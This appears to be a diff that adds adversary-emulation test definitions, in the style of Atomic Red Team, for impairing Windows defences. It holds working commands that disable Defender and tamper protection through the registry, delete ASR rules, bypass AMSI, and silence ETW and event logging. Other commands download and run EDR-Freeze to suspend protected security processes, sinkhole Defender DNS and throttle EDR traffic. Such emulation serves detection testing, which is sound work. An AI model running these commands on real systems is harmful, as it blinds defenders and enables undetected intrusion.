+    \ Defender\\Real-Time Protection\" /v \"DisableRoutinelyTakingAction\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableScanOnRealtimeEnable\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableScriptScanning\" /t REG_DWORD /d\
+    \ \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Reporting\" /v \"DisableEnhancedNotifications\" /t REG_DWORD /d \"\
+    0\" /f >NUL 2>nul \nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\\
+    SpyNet\" /v \"DisableBlockAtFirstSeen\" /t REG_DWORD /d \"0\" /f >NUL 2>nul\n\
+    reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" /v \"\
+    SpynetReporting\" /t REG_DWORD /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Policies\\Microsoft\\Windows Defender\\MpEngine\" /v \"MpEnablePus\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender Security Center\\App and Browser protection\" /v \"DisallowExploitProtectionOverride\"\
+    \ /t REG_DWORD /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Microsoft\\Windows\
+    \ Defender\\Features\" /v \"TamperProtection\"  /t REG_DWORD /d \"1\" /f >NUL\
+    \ 2>nul\nreg add \"HKLM\\software\\microsoft\\windows defender\\spynet\" /v \"\
+    SubmitSamplesConsent\" /t REG_DWORD /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Microsoft\\Windows Defender\" /v \"PUAProtection\" /t REG_DWORD /d \"1\" /f >NUL\
+    \ 2>nul\n"
+  input_arguments: {}
+- name: Tamper with Windows Defender Registry - Powershell
+  description: Disable Windows Defender by tampering with windows defender registry
+    through powershell
+  command: "Set-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\"\
+    \ -Name \"DisableAntiSpyware\" -Value 1 \nSet-ItemProperty \"HKLM:\\Software\\\
+    Policies\\Microsoft\\Windows Defender\" -Name \"DisableAntiVirus\" -Value 1 \n\
+    Set-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time\
+    \ Protection\" -Name \"DisableBehaviorMonitoring\" -Value 1 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\"\
+    \ -Name \"DisableIntrusionPreventionSystem\" -Value 1 \nSet-ItemProperty \"HKLM:\\\
+    Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" -Name\
+    \ \"DisableIOAVProtection\" -Value 1 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\\
+    Microsoft\\Windows Defender\\Real-Time Protection\" -Name \"DisableOnAccessProtection\"\
+    \ -Value 1 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" -Name \"DisableRealtimeMonitoring\" -Value\
+    \ 1 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\\
+    Real-Time Protection\" -Name \"DisableRoutinelyTakingAction\" -Value 1 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\"\
+    \ -Name \"DisableScanOnRealtimeEnable\" -Value 1 \nSet-ItemProperty \"HKLM:\\\
+    Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" -Name\
+    \ \"DisableScriptScanning\" -Value 1 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\\
+    Microsoft\\Windows Defender\\Reporting\" -Name \"DisableEnhancedNotifications\"\
+    \ -Value 1  \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\SpyNet\" -Name \"DisableBlockAtFirstSeen\" -Value 1 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" -Name \"\
+    SpynetReporting\" -Value 0 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\\
+    Windows Defender\\MpEngine\" -Name \"MpEnablePus\" -Value 0 \nSet-ItemProperty\
+    \ \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender Security Center\\App\
+    \ and Browser protection\" -Name \"DisallowExploitProtectionOverride\" -Value\
+    \ 0 \nSet-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows Defender\\Features\"\
+    \ -Name \"TamperProtection\"  -Value 0 \nSet-ItemProperty \"HKLM:\\software\\\
+    microsoft\\windows defender\\spynet\" -Name \"SubmitSamplesConsent\" -Value 0\
+    \ \nSet-ItemProperty \"HKLM:\\Software\\Microsoft\\Windows Defender\" -Name \"\
+    PUAProtection\" -Value 0 \n"
+  cleanup: "Set-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\"\
+    \ -Name \"DisableAntiSpyware\" -Value 0 \nSet-ItemProperty \"HKLM:\\Software\\\
+    Policies\\Microsoft\\Windows Defender\" -Name \"DisableAntiVirus\" -Value 0\n\
+    Set-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time\
+    \ Protection\" -Name \"DisableBehaviorMonitoring\" -Value 0 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\"\
+    \ -Name \"DisableIntrusionPreventionSystem\" -Value 0\nSet-ItemProperty \"HKLM:\\\
+    Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" -Name\
+    \ \"DisableIOAVProtection\" -Value 0 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\\
+    Microsoft\\Windows Defender\\Real-Time Protection\" -Name \"DisableOnAccessProtection\"\
+    \ -Value 0 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" -Name \"DisableRealtimeMonitoring\" -Value\
+    \ 0 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\\
+    Real-Time Protection\" -Name \"DisableRoutinelyTakingAction\" -Value 0 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\"\
+    \ -Name \"DisableScanOnRealtimeEnable\" -Value 0 \nSet-ItemProperty \"HKLM:\\\
+    Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" -Name\
+    \ \"DisableScriptScanning\" -Value 0 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\\
+    Microsoft\\Windows Defender\\Reporting\" -Name \"DisableEnhancedNotifications\"\
+    \ -Value 0  \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\SpyNet\" -Name \"DisableBlockAtFirstSeen\" -Value 0\nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" -Name \"\
+    SpynetReporting\" -Value 1 \nSet-ItemProperty \"HKLM:\\Software\\Policies\\Microsoft\\\
+    Windows Defender\\MpEngine\" -Name \"MpEnablePus\" -Value 1 \nSet-ItemProperty\
+    \ \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender Security Center\\App\
+    \ and Browser protection\" -Name \"DisallowExploitProtectionOverride\" -Value\
+    \ 1 \nSet-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows Defender\\Features\"\
+    \ -Name \"TamperProtection\"  -Value 1\nSet-ItemProperty \"HKLM:\\software\\microsoft\\\
+    windows defender\\spynet\" -Name \"SubmitSamplesConsent\" -Value 1 \nSet-ItemProperty\
+    \ \"HKLM:\\Software\\Microsoft\\Windows Defender\" -Name \"PUAProtection\" -Value\
+    \ 1 \n"
+  input_arguments: {}
+- name: Delete Microsoft Defender ASR Rules - InTune
+  description: This test simulates the deletion of the ASR rules loaded by Microsoft
+    Defender using the registry. Depending on the deployment, rules can be pushed
+    either using GPO or InTune, This test simulates an InTune-based rules deployment.
+  command: "$registryPath = \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\\
+    Policy Manager\"\n\nif (-not (Test-Path $registryPath)) {\n  New-Item -Path $registryPath\
+    \ -Force\n  Write-Host \"Registry key created: $registryPath\"\n}\n\n$registryValueName\
+    \ = \"ASRRules\"\n\nif (Test-Path \"$registryPath\\$registryValueName\") {\n \
+    \ Remove-ItemProperty -Path $registryPath -Name $registryValueName\n  Write-Host\
+    \ \"Registry value deleted: $registryValueName\"\n} else {\n  New-ItemProperty\
+    \ -Path $registryPath -Name $registryValueName -PropertyType String -Value \"\
+    36190899-1602-49e8-8b27-eb1d0a1ce869=1\" -Force\n  Write-Host \"Registry value\
+    \ created: $registryValueName\"\n}\n\n\nRemove-ItemProperty -Path $registryPath\
+    \ -Name $registryValueName\nWrite-Host \"Registry value deleted: $registryValueName\""
+  cleanup: ''
+  input_arguments: {}
+- name: Delete Microsoft Defender ASR Rules - GPO
+  description: This test simulates the deletion of the ASR rules loaded by Microsoft
+    Defender using the registry. Depending on the deployment, rules can be pushed
+    either using GPO or InTune, This test simulates a GPO-based rules deployment.
+  command: "$registryPath = \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\\
+    Windows Defender Exploit Guard\\ASR\\Rules\"\n\nif (-not (Test-Path $registryPath))\
+    \ {\n    New-Item -Path $registryPath -Force\n    Write-Host \"Registry key created:\
+    \ $registryPath\"\n}\n\n$newValueName = \"36190899-1602-49e8-8b27-eb1d0a1ce869\"\
+    \n$newValueData = \"1\"\nNew-ItemProperty -Path $registryPath -Name $newValueName\
+    \ -PropertyType String -Value $newValueData -Force\nWrite-Host \"Registry value\
+    \ created: $newValueName with data $newValueData\"\n\nRemove-ItemProperty -Path\
+    \ $registryPath -Name $newValueName\nWrite-Host \"Registry value deleted: $newValueName\""
+  cleanup: ''
+  input_arguments: {}
+- name: AMSI Bypass - Create AMSIEnable Reg Key
+  description: 'Threat Actor could disable the AMSI function by adding a registry
+    value name “AmsiEnable” to the registry key “HKCU\Software\Microsoft\Windows Script\Settings\AmsiEnable”
+    and set its value to 0.
+
+    Ref: https://mostafayahiax.medium.com/hunting-for-amsi-bypassing-methods-9886dda0bf9d'
+  command: 'New-Item -Path "HKCU:\Software\Microsoft\Windows Script\Settings" -Force
+    | Out-Null
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Windows Script\Settings" -Name
+    "AmsiEnable" -Value 0 -PropertyType DWORD -Force | Out-Null
+
+    '
+  cleanup: 'Remove-Item -Path "HKCU:\Software\Microsoft\Windows Script\Settings" -Recurse
+    -Force 2> $null
+
+    '
+  input_arguments: {}
+- name: Disable EventLog-Application Auto Logger Session Via Registry - Cmd
+  description: This native simulates an activity where an attacker disables the EventLog-Application
+    ETW Auto Logger session using the reg.exe utility to update the Windows registry
+    value "Start". This would effectivly disable the Event log application channel.
+    The changes would only take effect after a restart.
+  command: reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application"
+    /v "Start" /t REG_DWORD /d "0" /f
+  cleanup: reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application"
+    /v "Start" /t REG_DWORD /d "1" /f
+  input_arguments: {}
+- name: Disable EventLog-Application Auto Logger Session Via Registry - PowerShell
+  description: This native simulates an activity where an attacker disables the EventLog-Application
+    ETW Auto Logger session using the powershell.exe "New-ItemProperty" cmdlet to
+    update the Windows registry value "Start". This would effectivly disable the Event
+    log application channel. The changes would only take effect after a restart.
+  command: New-ItemProperty -Path HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application
+    -Name Start -Value 0 -PropertyType "DWord" -Force
+  cleanup: New-ItemProperty -Path HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application
+    -Name Start -Value 1 -PropertyType "DWord" -Force
+  input_arguments: {}
+- name: Disable EventLog-Application ETW Provider Via Registry - Cmd
+  description: This native simulates an activity where an attacker disables a specific
+    ETW provider from the EventLog-Application ETW Auto Logger session using the reg.exe
+    utility to update the Windows registry value "Enabled". This would effectivly
+    remove that provider from the session and cause to not emit any logs of that type.
+    The changes would only take effect after a restart.
+  command: reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\#{ETWProviderGUID}"
+    /v "Enabled" /t REG_DWORD /d "0" /f
+  cleanup: reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\#{ETWProviderGUID}"
+    /v "Enabled" /t REG_DWORD /d "1" /f
+  input_arguments:
+    ETWProviderGUID:
+      type: string
+      default: '{B6D775EF-1436-4FE6-BAD3-9E436319E218}'
+      description: Microsoft-Windows-SenseIR ETW Provider GUID
+- name: Disable EventLog-Application ETW Provider Via Registry - PowerShell
+  description: This native simulates an activity where an attacker disables a specific
+    ETW provider from the EventLog-Application ETW Auto Logger session using the powershell.exe
+    "New-ItemProperty" cmdlet to update the Windows registry value "Enabled". This
+    would effectivly remove that provider from the session and cause to not emit any
+    logs of that type. The changes would only take effect after a restart.
+  command: New-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\#{ETWProviderGUID}"
+    -Name Enabled -Value 0 -PropertyType "DWord" -Force
+  cleanup: New-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\#{ETWProviderGUID}"
+    -Name Enabled -Value 1 -PropertyType "DWord" -Force
+  input_arguments:
+    ETWProviderGUID:
+      type: string
+      default: '{B6D775EF-1436-4FE6-BAD3-9E436319E218}'
+      description: Microsoft-Windows-SenseIR ETW Provider GUID
+- name: Freeze PPL-protected process with EDR-Freeze
+  description: This test utilizes the tool EDR-Freeze, which leverages the native
+    Microsoft binary WerFaultSecure.exe to suspend processes protected by the Protected
+    Process Light mechanism. PPL is a Windows security feature designed to safeguard
+    critical system processes — such as those related to antivirus, credential protection,
+    and system integrity — from tampering or inspection. These processes operate in
+    a restricted environment that prevents access even from administrators or debugging
+    tools, unless the accessing tool is signed and trusted by Microsoft. By using
+    WerFaultSecure.exe, which is inherently trusted by the operating system, EDR-Freeze
+    is able to bypass these restrictions and temporarily freeze PPL-protected processes
+    for analysis or testing purposes.
+  command: "# Enable SeDebugPrivilege\nAdd-Type -TypeDefinition @\"\nusing System;\n\
+    using System.Runtime.InteropServices;\n\npublic class TokenAdjuster {\n    [DllImport(\"\
+    advapi32.dll\", SetLastError = true)]\n    public static extern bool OpenProcessToken(IntPtr\
+    \ ProcessHandle, uint DesiredAccess, out IntPtr TokenHandle);\n\n    [DllImport(\"\
+    advapi32.dll\", SetLastError = true)]\n    public static extern bool LookupPrivilegeValue(string\
+    \ lpSystemName, string lpName, out long lpLuid);\n\n    [DllImport(\"advapi32.dll\"\
+    , SetLastError = true)]\n    public static extern bool AdjustTokenPrivileges(IntPtr\
+    \ TokenHandle, bool DisableAllPrivileges,\n        ref TOKEN_PRIVILEGES NewState,\
+    \ uint BufferLength, IntPtr PreviousState, IntPtr ReturnLength);\n\n    [StructLayout(LayoutKind.Sequential,\
+    \ Pack = 1)]\n    public struct TOKEN_PRIVILEGES {\n        public int PrivilegeCount;\n\
+    \        public long Luid;\n        public int Attributes;\n    }\n\n    public\
+    \ const int SE_PRIVILEGE_ENABLED = 0x00000002;\n    public const uint TOKEN_ADJUST_PRIVILEGES\
+    \ = 0x0020;\n    public const uint TOKEN_QUERY = 0x0008;\n\n    public static\
+    \ bool EnableSeDebugPrivilege() {\n        IntPtr hToken;\n        if (!OpenProcessToken(System.Diagnostics.Process.GetCurrentProcess().Handle,\
+    \ TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, out hToken))\n            return false;\n\
+    \n        long luid;\n        if (!LookupPrivilegeValue(null, \"SeDebugPrivilege\"\
+    , out luid))\n            return false;\n\n        TOKEN_PRIVILEGES tp = new TOKEN_PRIVILEGES();\n\
+    \        tp.PrivilegeCount = 1;\n        tp.Luid = luid;\n        tp.Attributes\
+    \ = SE_PRIVILEGE_ENABLED;\n\n        return AdjustTokenPrivileges(hToken, false,\
+    \ ref tp, 0, IntPtr.Zero, IntPtr.Zero);\n    }\n}\n\"@\n\n$result = [TokenAdjuster]::EnableSeDebugPrivilege()\n\
+    if ($result) {\n    Write-Host \"SeDebugPrivilege enabled successfully.\" -ForegroundColor\
+    \ Green\n} else {\n    Write-Host \"Failed to enable SeDebugPrivilege.\" -ForegroundColor\
+    \ Red\n    exit 1\n}\n\n# Get basic process info\n$process = Get-Process -Name\
+    \ $#{processName} -ErrorAction Stop\n$processName = $process.ProcessName\nWrite-Host\
+    \ \"Process Name: $processName)\"\nWrite-Host \"PID: $($process.Id)\"\n      \
+    \  \n# Get executable path and user info\n$query = \"SELECT * FROM Win32_Process\
+    \ WHERE Name = '$processName.exe'\"\n$wmiProcess = Get-WmiObject -Query $query\n\
+    \n$owner = $wmiProcess.GetOwner()\n    Write-Host \"User: $($owner.Domain)\\$($owner.User)\"\
+    \n\n\n# Get the folder of the current script\n$scriptFolder = Split-Path -Parent\
+    \ $MyInvocation.MyCommand.Definition\n\n# Download latest EDR-Freeze package and\
+    \ extract (force replace)\n$downloadUrl = \"https://github.com/TwoSevenOneT/EDR-Freeze/releases/download/main/EDR-Freeze_1.0.zip\"\
+    \n$zipPath = Join-Path $scriptFolder \"EDR-Freeze_1.0.zip\"\nWrite-Host \"Downloading\
+    \ latest EDR-Freeze from $downloadUrl\" -ForegroundColor Cyan\ntry {\n    Invoke-WebRequest\
+    \ -Uri $downloadUrl -OutFile $zipPath -UseBasicParsing -ErrorAction Stop\n   \
+    \ Write-Host \"Download completed: $zipPath\" -ForegroundColor Green\n    $extractFolder\
+    \ = $scriptFolder\n    if (Test-Path $zipPath) {\n        Write-Host \"Extracting\
+    \ archive to $extractFolder (overwriting existing files)\" -ForegroundColor Cyan\n\
+    \        if (Test-Path $extractFolder) {\n            # Ensure target exe not\
+    \ locked; attempt to stop any running instance silently\n            Get-Process\
+    \ -Name \"EDR-Freeze_1.0\" -ErrorAction SilentlyContinue | Stop-Process -Force\
+    \ -ErrorAction SilentlyContinue\n        }\n        Add-Type -AssemblyName System.IO.Compression.FileSystem\
+    \ 2>$null\n        # Custom extraction routine (overwrite existing) compatible\
+    \ with .NET Framework (no bool overwrite overload)\n        $archive = $null\n\
+    \        try {\n            $archive = [System.IO.Compression.ZipFile]::OpenRead($zipPath)\n\
+    \            foreach ($entry in $archive.Entries) {\n                if ([string]::IsNullOrWhiteSpace($entry.FullName))\
+    \ { continue }\n                if ($entry.FullName.EndsWith('/')) { # directory\
+    \ entry\n                    $dirPath = Join-Path $extractFolder $entry.FullName\n\
+    \                    if (-not (Test-Path $dirPath)) { New-Item -ItemType Directory\
+    \ -Path $dirPath -Force | Out-Null }\n                    continue\n         \
+    \       }\n                $destPath = Join-Path $extractFolder $entry.FullName\n\
+    \                $destDir = Split-Path $destPath -Parent\n                if (-not\
+    \ (Test-Path $destDir)) { New-Item -ItemType Directory -Path $destDir -Force |\
+    \ Out-Null }\n                if (Test-Path $destPath) { Remove-Item -Path $destPath\
+    \ -Force -ErrorAction SilentlyContinue }\n                try {\n            \
+    \        # Use static extension method (PowerShell 5.1 compatible)\n         \
+    \           [System.IO.Compression.ZipFileExtensions]::ExtractToFile($entry, $destPath,\
+    \ $false)\n                } catch {\n                    Write-Host \"Failed\
+    \ to extract entry $($entry.FullName): $_\" -ForegroundColor Yellow\n        \
+    \        }\n            }\n            Write-Host \"Extraction completed.\" -ForegroundColor\
+    \ Green\n        } finally {\n            if ($archive) { $archive.Dispose() }\n\
+    \        }\n    }\n} catch {\n    Write-Host \"Failed to download or extract EDR-Freeze:\
+    \ $_\" -ForegroundColor Red\n}\n\n# Wait 15s before putting targeted process before\
+    \ putting it in the comma\nWrite-Host \"Waiting 15s before putting $processName\
+    \ in the comma\" -ForegroundColor Yellow\nStart-Sleep -Seconds 5\nWrite-Host \"\
+    Waiting 10s before putting $processName in the comma\" -ForegroundColor Yellow\n\
+    Start-Sleep -Seconds 5\nWrite-Host \"Waiting 5s before putting $processName in\
+    \ the comma\" -ForegroundColor Yellow\nStart-Sleep -Seconds 3\nWrite-Host \"Waiting\
+    \ 2s before putting $processName in the comma\" -ForegroundColor Yellow\nStart-Sleep\
+    \ -Seconds 2\n\n# Put targeted  process in the comma for 15s\n# Discover the EDR-Freeze\
+    \ executable dynamically (pick most recent if multiple)\n$edrFreezeExeName = Get-ChildItem\
+    \ -Path $scriptFolder -Filter 'EDR-Freeze_*.exe' -ErrorAction SilentlyContinue\
+    \ |\n    Sort-Object LastWriteTime -Descending |\n    Select-Object -First 1 -ExpandProperty\
+    \ Name\nif (-not $edrFreezeExeName) {\n    Write-Host \"No EDR-Freeze executable\
+    \ (EDR-Freeze_*.exe) found in $scriptFolder\" -ForegroundColor Red\n    exit 1\n\
+    }\n\n$edrFreezeExe = Join-Path $scriptFolder $edrFreezeExeName\nWrite-Host \"\
+    Using EDR-Freeze executable: $edrFreezeExeName\" -ForegroundColor Cyan\nWrite-Host\
+    \ \"$processName putted in the comma for 15s, by targetting Process ID $($htaProcess.Id)\"\
+    \ -ForegroundColor Yellow\nStart-Process -FilePath $edrFreezeExe -ArgumentList\
+    \ (\"$($process.Id) 15000\") | Out-Null"
+  cleanup: 'Remove-Item -Path $edrFreezeExe -Force -erroraction silentlycontinue
+
+    Write-Output "File deleted: $edrFreezeExe"'
+  input_arguments:
+    processName:
+      type: string
+      default: SecurityHealthService
+      description: PPL-protected process name to target
+- name: Disable Powershell ETW Provider - Windows
+  description: This test was created to disable the Microsoft Powershell ETW provider
+    by using the built-in Windows tool, logman.exe. This provider is used as a common
+    source of telemetry in AV/EDR solutions.
+  command: cmd /c "#{ps_exec_location}" -accepteula -i -s cmd.exe /c logman update
+    trace "#{session}" --p "#{provider}" -ets
+  cleanup: cmd /c "#{ps_exec_location}" -i -s cmd.exe /c logman update trace "#{session}"
+    -p "#{provider}" -ets
+  input_arguments:
+    ps_exec_location:
+      description: Location of PSExec.
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\pstools\PsExec.exe
+    session:
+      description: The session to disable.
+      type: string
+      default: EventLog-Application
+    provider:
+      description: The provider to disable.
+      type: string
+      default: Microsoft-Windows-Powershell
+- name: Disable .NET Event Tracing for Windows Via Registry (cmd)
+  description: Disables ETW for the .NET Framework using the reg.exe utility to update
+    the Windows registry
+  command: REG ADD HKLM\Software\Microsoft\.NETFramework /v ETWEnabled /t REG_DWORD
+    /d 0
+  cleanup: REG DELETE HKLM\Software\Microsoft\.NETFramework /v ETWEnabled /f > nul
+    2>&1
+  input_arguments: {}
+- name: Disable .NET Event Tracing for Windows Via Registry (powershell)
+  description: Disables ETW for the .NET Framework using PowerShell to update the
+    Windows registry
+  command: New-ItemProperty -Path HKLM:\Software\Microsoft\.NETFramework -Name ETWEnabled
+    -Value 0 -PropertyType "DWord" -Force
+  cleanup: REG DELETE HKLM\Software\Microsoft\.NETFramework /v ETWEnabled /f > $null
+    2>&1
+  input_arguments: {}
+- name: LockBit Black - Disable the ETW Provider of Windows Defender -cmd
+  description: 'An adversary can disable the ETW Provider of Windows Defender,
+
+    so nothing would be logged to Microsoft-Windows-Windows-Defender/Operational anymore.
+
+    https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-075a'
+  command: 'reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows
+    Defender/Operational" /v Enabled /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete "HKLM\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows
+    Defender/Operational" /v Enabled /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: LockBit Black - Disable the ETW Provider of Windows Defender -Powershell
+  description: 'An adversary can disable the ETW Provider of Windows Defender,
+
+    so nothing would be logged to Microsoft-Windows-Windows-Defender/Operational anymore.
+
+    https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-075a'
+  command: 'New-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows
+    Defender/Operational" -Name Enabled  -PropertyType DWord -Value 0 -Force
+
+    '
+  cleanup: 'Remove-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows
+    Defender/Operational" -Name Enabled -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Disable .NET Event Tracing for Windows Via Environment Variable HKCU Registry
+    - Cmd
+  description: Disables ETW for the .NET Framework by setting the COMPlus_ETWEnabled
+    environment variable to 0 in the HKCU registry using the reg.exe utility. In order
+    for changes to take effect a logout might be required.
+  command: REG ADD HKCU\Environment /v COMPlus_ETWEnabled /t REG_SZ /d 0 /f
+  cleanup: REG DELETE HKCU\Environment /v COMPlus_ETWEnabled /f > nul 2>&1
+  input_arguments: {}
+- name: Disable .NET Event Tracing for Windows Via Environment Variable HKCU Registry
+    - PowerShell
+  description: Disables ETW for the .NET Framework by setting the COMPlus_ETWEnabled
+    environment variable to 0 in the HKCU registry using PowerShell. In order for
+    changes to take effect a logout might be required.
+  command: New-ItemProperty -Path HKCU:\Environment -Name COMPlus_ETWEnabled -Value
+    0 -PropertyType "String" -Force
+  cleanup: Remove-ItemProperty -Path HKCU:\Environment -Name COMPlus_ETWEnabled
+  input_arguments: {}
+- name: Disable .NET Event Tracing for Windows Via Environment Variable HKLM Registry
+    - Cmd
+  description: Disables ETW for the .NET Framework by setting the COMPlus_ETWEnabled
+    environment variable to 0 in the HKLM registry using the reg.exe utility. In order
+    for changes to take effect a reboot might be required.
+  command: REG ADD "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment"
+    /v COMPlus_ETWEnabled /t REG_SZ /d 0 /f
+  cleanup: REG DELETE "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment"
+    /v COMPlus_ETWEnabled /f > nul 2>&1
+  input_arguments: {}
+- name: Disable .NET Event Tracing for Windows Via Environment Variable HKLM Registry
+    - PowerShell
+  description: Disables ETW for the .NET Framework by setting the COMPlus_ETWEnabled
+    environment variable to 0 in the HKLM registry using PowerShell. In order for
+    changes to take effect a reboot might be required.
+  command: New-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\Session
+    Manager\Environment" -Name COMPlus_ETWEnabled -Value 0 -PropertyType "String"
+    -Force
+  cleanup: Remove-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\Session
+    Manager\Environment" -Name COMPlus_ETWEnabled
+  input_arguments: {}
+- name: Block Cybersecurity communication by leveraging Windows Name Resolution Policy
+    Table
+  description: Adversaries are redirecting DNS queries to an incorrect or malicious
+    DNS server IP, thereby blocking legitimate communications and potentially compromising
+    the security infrastructure. This native test aims to respond with 127.0.0.1 when
+    a DNS query is made for endpoint.security.microsoft.com.
+  command: 'Add-DnsClientNrptRule -Namespace ".endpoint.security.microsoft.com" -NameServers
+    127.0.0.1 -Comment "Silenced by Name Resolution Policy Table"
+
+    Add-DnsClientNrptRule -Namespace "endpoint.security.microsoft.com" -NameServers
+    127.0.0.1 -Comment "Silenced by Name Resolution Policy Table"
+
+    Clear-DnsClientCache'
+  cleanup: "try {\n    # Get all current NRPT rules\n        $DnsClientNrptRules =\
+    \ Get-DnsClientNrptRule | Where-Object { $_.Comment -eq 'Silenced by Name Resolution\
+    \ Policy Table' }\n    \n    # Remove each NRPT rule\n        foreach ($rule in\
+    \ $DnsClientNrptRules) {\n            Remove-DnsClientNrptRule -Name $rule.Name\
+    \ -Force\n        }\n    \n    # Clear DNS client cache\n    Clear-DnsClientCache\n\
+    \    Write-Host \"All NRPT rules have been removed and the DNS cache has been\
+    \ cleared.\"\n}\n\ncatch {\n    Write-Host \"An error occurred: $_\"\n}\nClear-DnsClientCache"
+  input_arguments: {}
+- name: Throttle Cybersecurity Agent Network Traffic via QoS Policy
+  description: 'This test simulates an adversary impairing security agent capabilities
+    by applying Policy-Based Quality of Service (QoS) throttling rules to security
+    agent processes.
+
+
+    Unlike traditional evasion techniques (such as firewall-based blocking or process
+    termination), this approach leverages native Windows functionality to degrade,
+    rather than disable, defensive tooling:
+
+
+    - Uses built-in Windows QoS features to manipulate application bandwidth
+
+    - Limits network throughput to extremely low levels (e.g., 8 bits per second)
+
+    - Causes security agents to repeatedly time out when attempting to communicate
+    with their cloud backend
+
+
+    As a result, telemetry ingestion, alerting, and remote response capabilities may
+    be significantly degraded, while the agent itself continues to run and appear
+    operational.
+
+
+    This technique is inspired by research from Zero Salarium and the associated EDRChoker
+    tool (https://www.zerosalarium.com/2026/06/edrchoker-choking-telemetry-stream-block-edr.html),
+    which demonstrates how adversaries can exploit the reliance of modern EDR solutions
+    on persistent, low-latency cloud connectivity to create a temporary loss of visibility
+    without triggering traditional tampering detections.'
+  command: "New-NetQosPolicy -Name \"#{net_qos_policy_name}\" `\n  -AppPathNameMatchCondition\
+    \ \"#{process_name}\" `\n  -ThrottleRateActionBitsPerSecond #{throttle_rate} `\n\
+    \  -PolicyStore ActiveStore"
+  cleanup: Get-NetQosPolicy -PolicyStore ActiveStore | Where-Object { $_.Name -like
+    "*#{net_qos_policy_name}*" } | Remove-NetQosPolicy -Confirm:$false
+  input_arguments:
+    process_name:
+      type: string
+      default: MsSense.exe
